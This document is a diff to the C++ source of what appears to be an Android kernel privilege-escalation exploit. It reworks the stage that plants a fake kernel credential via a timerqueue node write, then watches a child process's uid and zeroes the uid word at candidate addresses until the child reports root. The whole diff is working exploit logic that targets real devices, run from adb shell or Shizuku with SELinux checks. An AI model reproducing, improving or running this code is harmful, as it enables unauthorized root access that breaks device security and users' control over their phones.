@@ -59,6 +59,15 @@ namespace lsprivilege::session::backend {
             return value;
         }
 
+        /* Diagnostic clock: the parked child stamps its uid samples with the
+         * same CLOCK_MONOTONIC, so its log lines can be ordered against ours. */
+        unsigned long long now_ms() {
+            struct timespec ts {};
+            clock_gettime(CLOCK_MONOTONIC, &ts);
+            return static_cast<unsigned long long>(ts.tv_sec) * 1000ULL +
+                   static_cast<unsigned long long>(ts.tv_nsec) / 1000000ULL;
+        }
+
         StageResult w1(ExploitSession &session) {
             if (attack::check_selinux_off()) {
                 pr_success("SELinux already permissive\n");
@@ -175,32 +184,122 @@ namespace lsprivilege::session::backend {
             const uintptr_t target = static_cast<uintptr_t>(
                     task + profile::task_cred_off());
             victim::w2_stage_context context = {.pipes = pipes};
-            const RetryPolicy policy{
-                .attempts = session.profile.w2_attempts(),
-                .settle_usec = session.profile.w2_settle_us(),
-                .write_backoff_usec = session.profile.w2_settle_us(),
-                .failure_reason = "write failed",
+            const uint32_t budget = session.profile.w2_attempts();
+            const uint32_t settle = static_cast<uint32_t>(session.profile.w2_settle_us());
+            /* rb_erase fires the write when the kernel finally reaps the stale
+             * node, which can be seconds after run_plant gave up: a failed
+             * write_stage may still have installed the fake cred.  The child's
+             * ids are the only oracle that survives the cred swap, and the uid
+             * it reports is the high half of the node address, which ties a
+             * live fake cred back to the plant that produced it. */
+            /* The child inherits our uid, which is only 2000 when the exploit
+             * runs from adb shell or Shizuku. */
+            uint32_t base_uid = 0;
+            bool have_base = false;
+            int silent = 0;
+            auto read_ids = [&](uint32_t ids[4]) {
+                if (!victim::probe_child_ids(&context, ids)) {
+                    silent++;
+                    return false;
+                }
+                silent = 0;
+                if (!have_base) {
+                    base_uid = ids[0];
+                    have_base = true;
+                }
+                return true;
             };
-            const bool rooted = retry_stage(
-                    policy, "W2: fake cred",
-                    [&](uint32_t) {
-                        if (!write_stage(session, target,
-                                         static_cast<int32_t>(
-                                                 memory::WriteMode::Credential),
-                                         "W2: fake cred")) {
-                            return false;
+            /* Only the high half of the cred address survives the pc write, so
+             * every candidate in the same 4 GiB window matches.  Try them
+             * newest first and remember the ones that did not take: retrying a
+             * wrong address burns a whole plant and is a blind 8-byte store. */
+            unsigned long long tried[64] = {};
+            int tried_n = 0;
+            uint32_t tried_uid = 0;
+            auto repair_uid = [&](uint32_t uid) {
+                if (uid != tried_uid) {
+                    tried_uid = uid;
+                    tried_n = 0;
+                }
+                unsigned long long cands[64] = {};
+                const int total = ptimer_candidates(cands, 64);
+                int pick = -1, matching = 0;
+                for (int i = total - 1; i >= 0; i--) {
+                    if (static_cast<uint32_t>(cands[i] >> 32) != uid) continue;
+                    matching++;
+                    bool seen = false;
+                    for (int t = 0; t < tried_n; t++) {
+                        if (tried[t] == cands[i]) {
+                            seen = true;
+                            break;
                         }
-                        /* rb_erase dirties uid/gid at cred+8 with the target;
-                         * the standalone chain repairs it with one zero write. */
-                        const uint64_t planted = ptimer_last_plant();
-                        return !planted ||
-                               write_stage(
-                                       session,
-                                       static_cast<uintptr_t>(planted + cred_uid_word_offset()),
-                                       static_cast<int32_t>(memory::WriteMode::Zero),
-                                       "W2: fake uid");
-                    },
-                    [&] { return victim::verify_w2_stage(&context); });
+                    }
+                    if (!seen) {
+                        pick = i;
+                        break;
+                    }
+                }
+                if (pick < 0) {
+                    /* Every candidate of this cred has been probed once; a new
+                     * landing may have replaced the cred, so start over. */
+                    if (matching > 0) tried_n = 0;
+                    return false;
+                }
+                pr_info("[t=%llums] W2 repair node=%#llx uid=%#x (%d matches)\n", now_ms(),
+                        static_cast<unsigned long long>(cands[pick]),
+                        static_cast<unsigned>(uid), matching);
+                /* Count the attempt either way: a plant that never lands must
+                 * not starve the candidates behind it. */
+                if (tried_n < 64) tried[tried_n++] = cands[pick];
+                if (!write_stage(session,
+                                 static_cast<uintptr_t>(
+                                         cands[pick] + cred_uid_word_offset()),
+                                 static_cast<int32_t>(memory::WriteMode::Zero),
+                                 "W2: fake uid")) {
+                    return false;
+                }
+                usleep(settle);
+                uint32_t after[4] = {};
+                return read_ids(after) && after[0] == 0;
+            };
+            bool rooted = false;
+            for (uint32_t round = 1; round <= budget && !rooted; round++) {
+                uint32_t ids[4] = {};
+                if (read_ids(ids)) {
+                    if (ids[0] == 0) {
+                        rooted = true;
+                        break;
+                    }
+                    if (ids[0] != base_uid && repair_uid(ids[0])) {
+                        rooted = true;
+                        break;
+                    }
+                }
+                if (silent >= 3) {
+                    pr_error("W2: child stopped answering; aborting\n");
+                    pr_error("W2: fake cred write did not verify; child left parked\n");
+                    return StageResult::Failed;
+                }
+                pr_info("[t=%llums] W2 fake cred round %u/%u\n", now_ms(), round, budget);
+                (void)write_stage(session, target,
+                                  static_cast<int32_t>(memory::WriteMode::Credential),
+                                  "W2: fake cred");
+                /* The landing shows up late, so keep watching the child and
+                 * repair the moment the fake cred is visible. */
+                for (int32_t i = 0; i < 6 && !rooted; i++) {
+                    usleep(200 * 1000);
+                    uint32_t seen[4] = {};
+                    if (!read_ids(seen)) {
+                        if (silent >= 3) break;
+                        continue;
+                    }
+                    if (seen[0] == 0) {
+                        rooted = true;
+                    } else if (seen[0] != base_uid) {
+                        rooted = repair_uid(seen[0]);
+                    }
+                }
+            }
             if (rooted) {
                 chain.ever_rooted = 1;
                 /* The reclaimed pages carry stale timerqueue nodes; a keeper
